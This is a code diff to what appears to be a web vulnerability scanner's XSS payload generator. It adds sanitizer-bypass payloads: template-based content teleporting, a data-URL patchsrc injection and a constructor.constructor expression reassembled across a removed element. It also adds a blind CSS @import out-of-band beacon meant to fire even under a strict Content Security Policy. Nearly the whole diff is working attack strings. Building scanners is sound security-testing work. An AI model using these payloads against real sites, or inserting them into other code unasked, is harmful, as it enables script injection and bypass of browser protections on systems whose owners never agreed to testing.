@@ -272,6 +272,11 @@ class PayloadGenerator:
         "<table><math><mtext><table><mglyph><style><!--</style><img src=x onerror={marker}>",
         # Depth-limit flattening (browsers cap parser nesting at ~512):
         "<svg>" * 600 + "<style><img src=x onerror={marker}>",
+        # Declarative partial updates (engine teleports content post-sanitize):
+        "<template for=\"x\"><style><img src=x onerror={marker}></style></template>",
+        "<template patchsrc=\"data:text/html,<img src=x onerror={marker}>\"></template>",
+        # Template-expression reassembly across a removed element:
+        "<div>{<x></x>{constructor.constructor('return {marker}')()}<x></x>}</div>",
     ]
 
     # ================================================================
@@ -2006,7 +2011,7 @@ def build_blind_payloads(
 
     templates = _BLIND_TEMPLATES.get(context) or _BLIND_TEMPLATES["html"]
     payload_context = _BLIND_CONTEXTS.get(context, PayloadContext.HTML)
-    return [
+    payloads = [
         Payload(
             template=template.format(beacon=beacon),
             context=payload_context,
@@ -2016,3 +2021,23 @@ def build_blind_payloads(
         )
         for template in templates
     ]
+    # CSS-only beacon: fires even where JavaScript execution is blocked
+    # (CSP without unsafe-inline, JS-disabled renderers) as long as the
+    # injected style is parsed.  The @import URL itself is the callback.
+    css_templates = {
+        "html": '<style>@import url("{callback}");</style>',
+        "attr_double": '"><style>@import url("{callback}");</style>',
+        "attr_single": "'><style>@import url(\"{callback}\");</style>",
+    }
+    css_template = css_templates.get(context)
+    if css_template:
+        payloads.append(
+            Payload(
+                template=css_template.format(callback=callback),
+                context=payload_context,
+                marker=marker,
+                description="Blind CSS out-of-band callback (@import)",
+                tamper_resistant=True,
+            )
+        )
+    return payloads
